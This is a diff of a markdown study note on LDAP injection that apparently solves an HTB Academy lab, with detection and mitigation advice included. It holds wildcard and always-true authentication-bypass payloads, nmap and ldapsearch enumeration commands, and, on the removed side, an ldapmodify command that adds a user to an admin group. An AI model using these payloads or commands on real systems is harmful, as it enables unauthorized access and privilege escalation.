@@ -7,140 +7,166 @@ date: "2023-11-09"
 status: complete
 difficulty: intermediate
 ---
-
-# LDAP Injection Attacks
-
-> **🎯 Objective:** Exploit LDAP injection vulnerabilities in web applications to bypass authentication and access sensitive directory information.
+---
 
 ---
 
-## 📋 Overview
+# 🔍 LDAP Injection Attacks
 
-LDAP (Lightweight Directory Access Protocol) injection attacks target web applications that use LDAP for authentication or user management. By injecting special characters into LDAP queries, attackers can bypass authentication mechanisms and manipulate directory searches to gain unauthorized access.
+> [!ABSTRACT] Objective
+> Exploit LDAP injection vulnerabilities in web applications to bypass authentication and access sensitive directory information.
 
-**Key Concepts:**
-- LDAP Injection
-- Authentication Bypass
-- Information Disclosure
-- Input Validation
+> [!INFO] Overview
+> **LDAP Injection** attacks target web applications that use **LDAP (Lightweight Directory Access Protocol)** for authentication or user management. By injecting special characters into LDAP queries, attackers can bypass authentication and manipulate directory searches.
 
 ---
 
-## 🔍 Phase 1: Discovery & Enumeration
+## 🧪 HTB Academy Lab Solution
 
-### Initial Reconnaissance
-```bash
-nmap -p- -sC -sV --open --min-rate=1000 TARGET
-```
+> [!SUCCESS] Lab: Authentication Bypass
+> **Question:** "After bypassing the login, what is the website 'Powered by'?"
 
-**Expected results:**
-- `80/tcp open http Apache httpd 2.4.41 (Ubuntu)`
-- `389/tcp open ldap OpenLDAP 2.2.X - 2.3.X`
+> [!EXAMPLE] Step 1: Service Discovery
+> ```bash
+> # Nmap scan to identify services
+> nmap -p- -sC -sV --open --min-rate=1000 TARGET
+> 
+> # Expected results:
+> # 80/tcp  open  http    Apache httpd 2.4.41 (Ubuntu)
+> # 389/tcp open  ldap    OpenLDAP 2.2.X - 2.3.X
+> ```
 
-### Service-Specific Enumeration
-```bash
-ldapsearch -x -h TARGET -b "dc=example,dc=com" "(objectClass=*)"
-```
+> [!EXAMPLE] Step 2: LDAP Injection Attack
+> ```bash
+> # Navigate to login page
+> # URL: http://TARGET/
+> 
+> # LDAP injection payloads for authentication bypass:
+> Username: *
+> Password: *
+> 
+> # Alternative payloads:
+> Username: admin
+> Password: *
+> 
+> Username: *
+> Password: password
+> ```
 
----
-
-## 💥 Phase 2: Vulnerability Identification
-
-### Common Findings Matrix
-
-| Finding | Impact | Severity |
-|---|---|---|
-| LDAP Injection Vulnerabilities | Unauthorized access to protected resources | High |
-| Authentication Bypass | Administrative privilege escalation | Critical |
-| Information Disclosure | User credentials and attributes disclosure | Medium |
-
-### Misconfiguration Checklist
-- [ ] Weak input validation in authentication forms
-- [ ] Use of wildcard characters in queries
-- [ ] Lack of parameterized query usage
-
----
-
-## ⚔️ Phase 3: Exploitation
-
-### Attack Vector 1: Authentication Bypass via LDAP Injection
-```bash
-# Navigate to login page
-# URL: http://TARGET/
-
-# LDAP injection payloads for authentication bypass:
-Username: *
-Password: *
-
-# Alternative payloads:
-Username: admin
-Password: *
-
-Username: *
-Password: password
-```
+> [!CHECK] Step 3: Post-Authentication Analysis
+> After successful login bypass, examine the page source. Look for "Powered by" information in:
+> - Page footer
+> - HTML comments  
+> - HTTP headers
+> - About/version pages
+> 
+> **Expected Answer:** Framework/CMS name from "Powered by" text *(extract from bypassed page)*
 
 ---
 
-## 🧠 Phase 4: Post-Exploitation
+## ⚔️ LDAP Injection Techniques
 
-### Privilege Escalation Paths
-```bash
-ldapsearch -x -h TARGET -b "dc=example,dc=com" "(memberOf=cn=admin,ou=groups,dc=example,dc=com)"
-```
+> [!INFO] Common Injection Characters
+> ```text
+> # Special LDAP characters for injection
+> *       # Wildcard - matches any number of characters
+> ( )     # Parentheses - group expressions  
+> |       # Logical OR operator
+> &       # Logical AND operator
+> ```
 
-### Persistence & Lateral Movement
-```bash
-# Add user to admin group
-ldapmodify -x -D "cn=admin,dc=example,dc=com" -w PASSWORD <<EOF
-dn: cn=user1,ou=users,dc=example,dc=com
-changetype: modify
-add: memberOf
-memberOf: cn=admin,ou=groups,dc=example,dc=com
-EOF
-```
+> [!EXAMPLE] Authentication Bypass Payloads
+> ```text
+> # Wildcard injection
+> Username: *
+> Password: *
+> 
+> # Always-true conditions  
+> Username: (cn=*)
+> Password: anything
+> 
+> Username: (objectClass=*)
+> Password: anything
+> ```
 
----
-
-## 🗺️ Exam Mental Model
-
-```text
-LDAP Injection -> Authentication Bypass -> Information Disclosure -> Privilege Escalation
-```
-
-> [!SUCCESS] LDAP Injection Rule of Thumb
-> Always test authentication forms with wildcard characters to detect injection vulnerabilities.
-
----
-
-## 🛡️ Defensive Perspective
-
-| Attack | Detection | Mitigation |
-|---|---|---|
-| LDAP Injection | Log analysis for anomalous queries | Input validation and parameterized queries |
-| Authentication Bypass | Monitor failed/successful logins | Least privilege principle |
-
----
-
-## 📚 Key Takeaways
-
-> [!ABSTRACT] Must Remember
-> 1. LDAP injection can bypass authentication mechanisms.
-> 2. Use wildcard characters to test for injection vulnerabilities.
-> 3. Implement input validation and parameterized queries.
+> [!ATTENTION] Query Structure Manipulation
+> Understanding how the backend query changes is critical for crafting advanced payloads.
+> 
+> **Original LDAP query:**
+> ```text
+> (&(objectClass=user)(sAMAccountName=$username)(userPassword=$password))
+> ```
+> 
+> **Injected query with `*`:**
+> ```text
+> (&(objectClass=user)(sAMAccountName=*)(userPassword=*))
+> # Result: Matches any user with any password
+> ```
 
 ---
 
-## 🔗 Related Topics
+## 🧠 Technical Details
 
-- [[LDAP-Basics]]
-- [[Authentication-Methods]]
-- [[Injection-Vulnerabilities]]
+> [!INFO] LDAP Query Components
+> ```text
+> # Standard authentication query structure
+> (&(objectClass=user)(uid=$username)(userPassword=$password))
+> 
+> # Components:
+> # & = AND operator
+> # objectClass=user = filter for user objects
+> # uid=$username = username field
+> # userPassword=$password = password field
+> ```
+
+> [!CHECK] Injection Points
+> - **Username fields** - Primary injection vector
+> - **Password fields** - Secondary injection vector  
+> - **Search filters** - Advanced injection opportunities
+> - **DN parameters** - Distinguished Name manipulation
+
+> [!INFO] Vulnerable Applications
+> - **Web portals** using LDAP authentication
+> - **Enterprise applications** with AD integration
+> - **Custom applications** with poor input validation
+> - **Legacy systems** without proper sanitization
 
 ---
 
-## 🧪 Practice
+## 💥 Impact Assessment
 
-- [ ] HTB Room: LDAP Injection
-- [ ] CTF Challenge: Web Application Security
-- [ ] Reproduce exploit manually without tools
+> [!DANGER] Authentication Bypass
+> - **Unauthorized access** to protected resources
+> - **Administrative privilege escalation**
+> - **User account enumeration**
+> - **Directory information disclosure**
+
+> [!DANGER] Information Disclosure
+> - **User credentials** and attributes
+> - **Organizational structure** data
+> - **Group memberships** and permissions
+> - **System configuration** details
+
+> [!DANGER] Attack Escalation
+> - **Lateral movement** through directory services
+> - **Privilege escalation** via group membership
+> - **Data exfiltration** from LDAP directory
+> - **Further application compromise**
+
+---
+
+## 🛡️ Detection & Mitigation
+
+> [!CHECK] Prevention
+> - **Input validation** - Sanitize all user inputs
+> - **Parameterized queries** - Use prepared statements
+> - **Least privilege** - Limit LDAP service account permissions
+> - **Escape special characters** - Remove LDAP metacharacters
+
+> [!CHECK] Detection
+> - **Log analysis** - Monitor for LDAP query anomalies
+> - **Authentication monitoring** - Track failed/successful logins
+> - **Input validation testing** - Regular security assessments
+
+> [!TLDR] Pro Tip
+> LDAP injection is often overlooked compared to SQL injection, but it's equally dangerous in enterprise environments with Active Directory integration. **Always test authentication forms with wildcard characters (`*`)** when you identify an LDAP backend.
